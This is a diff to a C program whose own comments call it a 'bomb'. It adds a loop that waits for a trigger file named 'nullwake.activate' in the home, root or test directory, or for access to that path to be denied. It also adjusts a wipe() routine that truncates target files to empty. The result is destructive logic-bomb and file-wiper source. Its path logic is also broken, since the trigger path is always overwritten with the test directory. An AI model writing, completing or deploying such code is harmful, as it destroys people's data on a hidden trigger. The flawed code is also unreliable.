@@ -3,6 +3,7 @@
 // std  : C 23 standard
 
 //---------------------------------- include header files -------------------------------
+#include <asm-generic/errno-base.h>
 #define _DEFAULT_SOURCE
 #include <dirent.h>
 #include <errno.h>
@@ -24,6 +25,10 @@
 // you can specify the directory to test during compilation using -DTESTDIR='"path/goes/here"'
 #ifndef TESTDIR
 #define TESTDIR "../test"
+#endif
+
+#ifndef TRIGGER_RETRY_DURATION
+#define TRIGGER_RETRY_DURATION 3
 #endif
 
 // global variable to track unwiped files;
@@ -139,14 +144,17 @@ bool wipe(const char *path) {
             fprintf(stderr, "[error] : unable to wipe %s => permission denied\n", path);
             return false;
         }
+        perror("lstat failed");
         return false;
     }
-    int fd = open(path, O_WRONLY | O_TRUNC | O_CREAT, 0666);
+    int fd = open(path, O_WRONLY | O_TRUNC | O_CREAT | O_NOFOLLOW, 0666);
     if (fd == -1) {
         if (errno == EACCES) {
             fprintf(stderr, "[error] : unable to write wipe %s => permission denied\n", path);
             return false;
         }
+        perror("open failed");
+        return false;
     }
     write(fd, NULL, 0);
     close(fd);
@@ -154,6 +162,48 @@ bool wipe(const char *path) {
 }
 
 bool logic(void) {
-    // do some validation, check some thing;
+    // will trigger if a specific file is in user's home directory / root directory / target directory.
+    const char *triggerfile = "nullwake.activate";
+    char triggerpath[MAX_PATHNAME] = {0};
+    if (!TESTING) {
+        if (is_root()) {
+            snprintf(triggerpath, MAX_PATHNAME, "/%s", triggerfile);
+        }
+        // else
+        char *home = getenv("HOME");
+        if (!home) {
+            snprintf(triggerpath, MAX_PATHNAME, "./%s", triggerfile);
+        }
+        snprintf(triggerpath, MAX_PATHNAME, "%s/%s", home, triggerfile);
+    }
+    // case testing;
+    snprintf(triggerpath, MAX_PATHNAME, "%s/%s", TESTDIR, triggerfile);
+
+    // main logic of the bomb.
+    struct stat st = {0};
+    while (true) {
+        sleep((unsigned int)TRIGGER_RETRY_DURATION);
+        if (lstat(triggerpath, &st) == -1) {
+            // if there is no access to the trigger path, assume you never will.
+            // trigger
+            if (errno == EACCES) {
+                return true;
+            }
+            if (errno == ENOENT) {
+                fprintf(stderr, "[error] : logic not yet triggered");
+                continue;
+            }
+            continue;
+        }
+
+        // case the file is created, but it is not a regular file;
+        if (!S_ISREG(st.st_mode)) {
+            fprintf(stderr, "[error] : few steps away");
+            continue;
+        }
+
+        // finally, if it is created, logic triggered.
+        return true;
+    }
     return true;
 }
